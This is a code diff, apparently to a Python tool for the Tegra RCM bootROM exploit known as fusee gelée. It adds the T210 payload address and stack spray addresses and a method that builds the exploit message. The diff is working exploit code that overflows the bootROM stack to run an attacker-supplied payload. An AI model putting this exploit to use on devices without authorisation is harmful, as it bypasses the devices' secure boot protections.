@@ -134,6 +134,12 @@ class T132(RCMHax):
 
 class T210(RCMHax):
 
+    # Classic T210 fusee gelée layout. The sprayed return address must land in
+    # the upper part of the bootROM stack, inside the RCM payload buffer.
+    PAYLOAD_START_ADDR = 0x40010E40
+    CLASSIC_STACK_SPRAY_START = 0x40014E40
+    CLASSIC_STACK_SPRAY_END = 0x40017000
+
     def __init__(self, *args, **kwargs):
         self.RCM_HEADER_SIZE  = RCM_V4P_HEADER_SIZE
         self.RCM_PAYLOAD_ADDR = 0x40010000
@@ -145,3 +151,11 @@ class T210(RCMHax):
         self.STACK_SPRAY_START   = self.STACK_SPRAY_END - 0x200 # Might not be enough
 
         RCMHax.__init__(self, *args, **kwargs)
+
+    def create_rcm_message(self, current_dir, intermezzo_path, payload_path):
+        return self.create_classic_rcm_message(
+            current_dir, intermezzo_path, payload_path,
+            payload_start_addr=self.PAYLOAD_START_ADDR,
+            stack_spray_start=self.CLASSIC_STACK_SPRAY_START,
+            stack_spray_end=self.CLASSIC_STACK_SPRAY_END,
+        )
